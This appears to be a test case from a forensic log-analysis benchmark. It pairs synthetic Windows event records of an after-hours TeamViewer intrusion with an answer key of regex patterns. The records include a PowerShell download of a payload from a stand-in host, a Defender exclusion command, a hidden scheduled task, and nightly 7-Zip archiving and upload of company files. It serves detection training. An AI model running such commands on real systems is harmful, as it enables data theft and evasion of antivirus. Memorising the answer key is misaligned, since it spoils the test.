@@ -1,0 +1,108 @@
+{
+  "file": "trawl-case/1",
+  "id": "kestrel",
+  "about": "The IT supplier's TeamViewer account is abused after hours to install a hidden daily scheduled task and Defender exclusion that steals Customers, Finance, and Legal files over three evenings.",
+  "why_new": "Abuses the legitimate IT supplier's remote management tool after hours for slow multi-evening exfiltration rather than a weak-password TeamViewer break-in.",
+  "records": [
+    { "kind": "sign-in", "t": "2026-03-09 08:48:00", "who": "j.example", "how": "network", "address": "10.0.0.21" },
+    { "kind": "opened", "t": "2026-03-09 08:55:10", "who": "j.example", "path": "C:\\Example Ltd\\Customers\\Q1_Accounts.xlsx" },
+    { "kind": "sign-in", "t": "2026-03-09 09:05:00", "who": "s.sample", "how": "network", "address": "10.0.0.22" },
+    { "kind": "opened", "t": "2026-03-09 09:18:40", "who": "s.sample", "path": "C:\\Example Ltd\\Marketing\\Spring_Brochure.pdf" },
+    { "kind": "sign-in", "t": "2026-03-09 11:10:00", "who": "Administrator", "how": "remote desktop", "address": "10.0.0.15", "until": "2026-03-09 11:45:00" },
+    { "kind": "web-visit", "t": "2026-03-09 11:18:00", "who": "Administrator", "url": "https://status.vendor.example.com/updates", "title": "Vendor Patch Status" },
+    { "kind": "shared-folder", "t": "2026-03-09 11:23:00", "who": "Administrator", "share": "\\\\NAS01\\Backups" },
+    { "kind": "program", "t": "2026-03-09 11:25:15", "who": "Administrator", "path": "C:\\Windows\\System32\\robocopy.exe", "command": "robocopy.exe \"C:\\Example Ltd\\IT\" \\\\NAS01\\Backups\\IT_Docs /MIR" },
+    { "kind": "sign-in", "t": "2026-03-09 18:00:00", "who": "svc_backup", "how": "service" },
+    { "kind": "shared-folder", "t": "2026-03-09 18:01:00", "who": "svc_backup", "share": "\\\\NAS01\\Backups" },
+    { "kind": "program", "t": "2026-03-09 18:02:00", "who": "svc_backup", "path": "C:\\Windows\\System32\\robocopy.exe", "command": "robocopy.exe \"C:\\Example Ltd\" \\\\NAS01\\Backups\\FS01 /MIR /R:1 /W:1", "parent": "C:\\Windows\\System32\\svchost.exe" },
+    { "kind": "teamviewer", "t": "2026-03-09 22:10:00", "id": "1002003004", "name": "EXAMPLE-IT-SUPPORT", "who": "Administrator", "until": "2026-03-09 22:34:00" },
+    { "kind": "sign-in", "t": "2026-03-09 22:10:15", "who": "Administrator", "how": "desktop", "until": "2026-03-09 22:34:00" },
+    { "kind": "powershell", "t": "2026-03-09 22:14:00", "who": "Administrator", "text": "New-Item -ItemType Directory -Force -Path 'C:\\ProgramData\\NetDiag'; Invoke-WebRequest -Uri 'https://updates.netdiag.example.net/pkg/netdiag_svc.exe' -OutFile 'C:\\ProgramData\\NetDiag\\netdiag_svc.exe'" },
+    { "kind": "name-lookup", "t": "2026-03-09 22:14:10", "who": "Administrator", "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "name": "updates.netdiag.example.net", "address": "198.51.100.44" },
+    { "kind": "connection", "t": "2026-03-09 22:14:12", "who": "Administrator", "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "address": "198.51.100.44", "port": 443, "name": "updates.netdiag.example.net" },
+    { "kind": "file", "t": "2026-03-09 22:14:25", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "size": 842240 },
+    { "kind": "sent", "t": "2026-03-09 22:14:30", "who": "Administrator", "path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "until": "2026-03-09 22:15:00", "out": 4800, "in": 865000 },
+    { "kind": "defender-skip", "t": "2026-03-09 22:18:00", "path": "C:\\ProgramData\\NetDiag" },
+    { "kind": "powershell", "t": "2026-03-09 22:18:05", "who": "Administrator", "text": "Add-MpPreference -ExclusionPath 'C:\\ProgramData\\NetDiag'" },
+    { "kind": "task", "t": "2026-03-09 22:25:00", "who": "Administrator", "name": "NetDiagEveningSync", "command": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "args": "--mode sync --slot evening", "trigger": "daily", "hidden": true },
+    { "kind": "program", "t": "2026-03-09 22:28:00", "who": "Administrator", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "command": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe --check" },
+    { "kind": "name-lookup", "t": "2026-03-09 22:28:12", "who": "Administrator", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "name": "sync.telemetry.example.net", "address": "198.51.100.44" },
+    { "kind": "connection", "t": "2026-03-09 22:28:15", "who": "Administrator", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "address": "198.51.100.44", "port": 443, "name": "sync.telemetry.example.net" },
+    { "kind": "sign-in", "t": "2026-03-10 08:46:00", "who": "j.example", "how": "network", "address": "10.0.0.21" },
+    { "kind": "opened", "t": "2026-03-10 09:04:00", "who": "j.example", "path": "C:\\Example Ltd\\Customers\\Renewal_List_2026.xlsx" },
+    { "kind": "sign-in", "t": "2026-03-10 09:12:00", "who": "s.sample", "how": "network", "address": "10.0.0.22" },
+    { "kind": "opened", "t": "2026-03-10 10:22:00", "who": "s.sample", "path": "C:\\Example Ltd\\Finance\\March_Invoices.xlsx" },
+    { "kind": "sign-in", "t": "2026-03-10 18:00:00", "who": "svc_backup", "how": "service" },
+    { "kind": "program", "t": "2026-03-10 18:02:00", "who": "svc_backup", "path": "C:\\Windows\\System32\\robocopy.exe", "command": "robocopy.exe \"C:\\Example Ltd\" \\\\NAS01\\Backups\\FS01 /MIR /R:1 /W:1", "parent": "C:\\Windows\\System32\\svchost.exe" },
+    { "kind": "program", "t": "2026-03-10 21:30:05", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "command": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe --mode sync --slot evening", "parent": "C:\\Windows\\System32\\svchost.exe" },
+    { "kind": "program", "t": "2026-03-10 21:31:10", "who": "SYSTEM", "path": "C:\\Program Files\\7-Zip\\7z.exe", "command": "7z.exe a -mx5 C:\\ProgramData\\NetDiag\\cache01.dat \"C:\\Example Ltd\\Customers\"", "parent": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe" },
+    { "kind": "file", "t": "2026-03-10 21:33:40", "path": "C:\\ProgramData\\NetDiag\\cache01.dat", "size": 18420000, "deleted": "2026-03-10 21:46:10" },
+    { "kind": "name-lookup", "t": "2026-03-10 21:34:05", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "name": "sync.telemetry.example.net", "address": "198.51.100.44" },
+    { "kind": "connection", "t": "2026-03-10 21:34:08", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "address": "198.51.100.44", "port": 443, "name": "sync.telemetry.example.net" },
+    { "kind": "sent", "t": "2026-03-10 21:34:10", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "until": "2026-03-10 21:45:30", "out": 18910000, "in": 124000 },
+    { "kind": "sign-in", "t": "2026-03-11 08:50:00", "who": "j.example", "how": "network", "address": "10.0.0.21" },
+    { "kind": "opened", "t": "2026-03-11 09:30:00", "who": "j.example", "path": "C:\\Example Ltd\\Projects\\Site_Rollout.docx" },
+    { "kind": "sign-in", "t": "2026-03-11 14:00:00", "who": "Administrator", "how": "remote desktop", "address": "10.0.0.15", "until": "2026-03-11 14:28:00" },
+    { "kind": "web-visit", "t": "2026-03-11 14:08:00", "who": "Administrator", "url": "https://kb.example.net/server-patching", "title": "Windows Server Monthly Patching Notes" },
+    { "kind": "sign-in", "t": "2026-03-11 18:00:00", "who": "svc_backup", "how": "service" },
+    { "kind": "program", "t": "2026-03-11 18:02:00", "who": "svc_backup", "path": "C:\\Windows\\System32\\robocopy.exe", "command": "robocopy.exe \"C:\\Example Ltd\" \\\\NAS01\\Backups\\FS01 /MIR /R:1 /W:1", "parent": "C:\\Windows\\System32\\svchost.exe" },
+    { "kind": "program", "t": "2026-03-11 21:30:04", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "command": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe --mode sync --slot evening", "parent": "C:\\Windows\\System32\\svchost.exe" },
+    { "kind": "program", "t": "2026-03-11 21:31:15", "who": "SYSTEM", "path": "C:\\Program Files\\7-Zip\\7z.exe", "command": "7z.exe a -mx5 C:\\ProgramData\\NetDiag\\cache02.dat \"C:\\Example Ltd\\Finance\"", "parent": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe" },
+    { "kind": "file", "t": "2026-03-11 21:34:10", "path": "C:\\ProgramData\\NetDiag\\cache02.dat", "size": 21750000, "deleted": "2026-03-11 21:48:20" },
+    { "kind": "connection", "t": "2026-03-11 21:34:30", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "address": "198.51.100.44", "port": 443, "name": "sync.telemetry.example.net" },
+    { "kind": "sent", "t": "2026-03-11 21:34:35", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "until": "2026-03-11 21:47:50", "out": 22310000, "in": 138000 },
+    { "kind": "sign-in", "t": "2026-03-12 08:52:00", "who": "s.sample", "how": "network", "address": "10.0.0.22" },
+    { "kind": "opened", "t": "2026-03-12 10:14:00", "who": "s.sample", "path": "C:\\Example Ltd\\Finance\\Supplier_Ledger.xlsx" },
+    { "kind": "sign-in", "t": "2026-03-12 18:00:00", "who": "svc_backup", "how": "service" },
+    { "kind": "program", "t": "2026-03-12 18:02:00", "who": "svc_backup", "path": "C:\\Windows\\System32\\robocopy.exe", "command": "robocopy.exe \"C:\\Example Ltd\" \\\\NAS01\\Backups\\FS01 /MIR /R:1 /W:1", "parent": "C:\\Windows\\System32\\svchost.exe" },
+    { "kind": "program", "t": "2026-03-12 21:30:06", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "command": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe --mode sync --slot evening", "parent": "C:\\Windows\\System32\\svchost.exe" },
+    { "kind": "program", "t": "2026-03-12 21:31:20", "who": "SYSTEM", "path": "C:\\Program Files\\7-Zip\\7z.exe", "command": "7z.exe a -mx5 C:\\ProgramData\\NetDiag\\cache03.dat \"C:\\Example Ltd\\Legal\"", "parent": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe" },
+    { "kind": "file", "t": "2026-03-12 21:33:50", "path": "C:\\ProgramData\\NetDiag\\cache03.dat", "size": 14680000, "deleted": "2026-03-12 21:44:05" },
+    { "kind": "connection", "t": "2026-03-12 21:34:10", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "address": "198.51.100.44", "port": 443, "name": "sync.telemetry.example.net" },
+    { "kind": "sent", "t": "2026-03-12 21:34:15", "who": "SYSTEM", "path": "C:\\ProgramData\\NetDiag\\netdiag_svc.exe", "until": "2026-03-12 21:43:40", "out": 15090000, "in": 98000 }
+  ],
+  "facts": [
+    {
+      "fact": "The IT supplier's TeamViewer account (1002003004, EXAMPLE-IT-SUPPORT) connected to FS01 outside office hours on 9 March at 22:10.",
+      "when": "2026-03-09 22:10",
+      "words": ["1002003004", "EXAMPLE-IT-SUPPORT", "teamviewer[^.]{0,50}22:10"]
+    },
+    {
+      "fact": "During that session, PowerShell downloaded netdiag_svc.exe from updates.netdiag.example.net (198.51.100.44) into C:\\ProgramData\\NetDiag.",
+      "when": "2026-03-09 22:14",
+      "words": ["netdiag_svc\\.exe", "updates\\.netdiag\\.example\\.net", "198\\.51\\.100\\.44"]
+    },
+    {
+      "fact": "C:\\ProgramData\\NetDiag was excluded from Windows Defender scans.",
+      "when": "2026-03-09 22:18",
+      "words": ["exclu\\w*[^.]{0,40}NetDiag", "Add-MpPreference", "defender[^.]{0,40}NetDiag"]
+    },
+    {
+      "fact": "A hidden daily scheduled task named NetDiagEveningSync was created to run netdiag_svc.exe.",
+      "when": "2026-03-09 22:25",
+      "words": ["NetDiagEveningSync", "hidden[^.]{0,40}task", "scheduled task[^.]{0,40}netdiag"]
+    },
+    {
+      "fact": "On three consecutive evenings (10 to 12 March), netdiag_svc.exe used 7-Zip to pack Customers, Finance, and Legal into cache01.dat through cache03.dat, uploaded about 56 MB to sync.telemetry.example.net (198.51.100.44), and deleted each archive afterward.",
+      "when": "2026-03-10 21:30",
+      "words": ["cache0[1-3]\\.dat", "sync\\.telemetry\\.example\\.net", "7z\\.exe[^.]{0,50}Customers"]
+    }
+  ],
+  "ordinary": [
+    {
+      "fact": "Administrator connected from 10.0.0.15 during office hours on 9 and 11 March to copy IT documents to NAS01 and read patching notes.",
+      "when": "2026-03-09 11:10",
+      "words": ["status\\.vendor\\.example\\.com", "kb\\.example\\.net", "IT_Docs"]
+    },
+    {
+      "fact": "j.example and s.sample opened ordinary Customers, Marketing, Finance, and Projects files during weekday office hours.",
+      "when": null,
+      "words": ["Q1_Accounts\\.xlsx", "Spring_Brochure\\.pdf", "Supplier_Ledger\\.xlsx"]
+    },
+    {
+      "fact": "svc_backup ran the scheduled daily robocopy backup to \\\\NAS01\\Backups at 18:00 each evening.",
+      "when": null,
+      "words": ["svc_backup", "NAS01\\\\Backups", "robocopy[^.]{0,40}FS01"]
+    }
+  ]
+}
